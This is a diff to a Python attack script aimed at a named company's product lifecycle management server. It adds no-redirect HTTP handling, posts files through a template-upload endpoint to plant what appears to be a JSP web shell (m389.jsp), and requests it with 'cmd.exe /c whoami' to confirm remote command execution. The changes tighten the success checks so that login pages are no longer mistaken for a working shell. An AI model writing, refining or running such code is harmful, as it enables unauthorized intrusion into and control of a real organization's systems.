@@ -34,14 +34,31 @@ TARGETS = {
     'plmprod':   {'url': 'https://plmprod.gapinc.com/WebAccess/', 'action': 'plmprod'},
 }
 
-def http(url, method='GET', body=None, headers=None, timeout=25):
+class _NoRedirect(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self, *a, **k):
+        return None
+
+_OPENER_PLAIN = None
+_OPENER_NOREDIR = None
+
+def _opener(follow):
+    global _OPENER_PLAIN, _OPENER_NOREDIR
+    if follow:
+        if _OPENER_PLAIN is None:
+            _OPENER_PLAIN = urllib.request.build_opener()
+        return _OPENER_PLAIN
+    if _OPENER_NOREDIR is None:
+        _OPENER_NOREDIR = urllib.request.build_opener(_NoRedirect)
+    return _OPENER_NOREDIR
+
+def http(url, method='GET', body=None, headers=None, timeout=25, follow=True):
     h = dict(HDRS)
     h.update(headers or {})
     data = body.encode() if isinstance(body, str) else body
     req = urllib.request.Request(url, data=data, method=method, headers=h)
     t0 = time.time()
     try:
-        r = urllib.request.urlopen(req, timeout=timeout, context=CTX)
+        r = _opener(follow).open(req, timeout=timeout)
         code, raw, rh = r.status, r.read(), dict(r.headers)
         sc = r.headers.get_all('Set-Cookie') or []
         err = None
@@ -328,7 +345,7 @@ def plm_call(mod, op, forms=None, files=None, ck=''):
         if part.strip().startswith('CSRFToken='):
             h['CSRFToken'] = part.split('=', 1)[1].strip()
     return http(PLM_RH + '?Module=%s&Operation=%s&Fmt.Version=2&OutputJSON=2' % (mod, op),
-                'POST', body, h)
+                'POST', body, h, follow=False)
 
 def act_plmprod(extra):
     res = {'target': 'plmprod', 'session': {}, 'attempts': [], 'readback': {},
@@ -376,18 +393,24 @@ def act_plmprod(extra):
     ]:
         rec(tag, plm_call('DocumentGenerator', 'UploadTemplate', forms, files, ck=ck))
 
+    def looks_login(b):
+        b = b[:4000].lower()
+        return (b'login.html' in b or b'<title>login' in b or b'name="password"' in b
+                or b'name="loginid"' in b)
+
     for p in ['/WebAccess/m389.jsp?c=cmd.exe%20/c%20whoami', '/WebAccess/m389z.txt',
               '/m389.jsp?c=cmd.exe%20/c%20whoami', '/m389z.txt']:
-        r = http(PLM_BASE + p)
+        r = http(PLM_BASE + p, follow=False)
         body = r['body']
         ent = {'code': r['code'], 'len': len(body),
                'marker': MARK in body,
                'head': body[:200].decode('utf-8', 'replace')}
         res['readback'][p] = ent
-        if r['code'] == 200 and MARK in body:
+        if r['code'] == 200 and MARK in body and not looks_login(body):
             res['success'] = True
-        if r['code'] == 200 and 'm389.jsp?' in p and len(body) > 0 \
-                and b'JasperException' not in body and b'HTTP Status 404' not in body:
+        if r['code'] == 200 and 'm389.jsp?' in p and 0 < len(body) < 20000 \
+                and not looks_login(body) and b'JasperException' not in body \
+                and b'HTTP Status 404' not in body:
             res['success'] = True
 
     for a in res['attempts']:
